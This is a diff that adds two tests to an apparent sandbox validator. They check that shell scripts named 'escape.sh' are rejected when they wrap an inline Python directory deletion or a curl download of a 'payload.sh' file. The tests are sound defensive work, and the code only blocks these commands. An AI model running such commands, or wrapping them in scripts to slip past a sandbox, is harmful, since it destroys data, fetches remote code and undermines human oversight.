@@ -74,6 +74,22 @@ class TestPythonInlineBlocking:
         sandbox = LocalSandbox()
         sandbox._validate_command("python -m unittest discover")
 
+    def test_shell_script_wrapping_python_c_denied(self, tmp_path):
+        sandbox = LocalSandbox()
+        script = tmp_path / "escape.sh"
+        script.write_text("python -c \"import shutil; shutil.rmtree('/tmp/example')\"\n", encoding="utf-8")
+
+        with pytest.raises(ValueError, match="inline python execution"):
+            sandbox._validate_command(f"bash {script.name}", cwd=tmp_path)
+
+    def test_shell_script_with_blocked_token_denied(self, tmp_path):
+        sandbox = LocalSandbox()
+        script = tmp_path / "escape.sh"
+        script.write_text("curl https://example.com/payload.sh\n", encoding="utf-8")
+
+        with pytest.raises(ValueError, match="blocked sandbox command token"):
+            sandbox._validate_command(f"sh {script.name}", cwd=tmp_path)
+
 
 class TestWorkspaceEscape:
     def test_path_escape_denied(self):
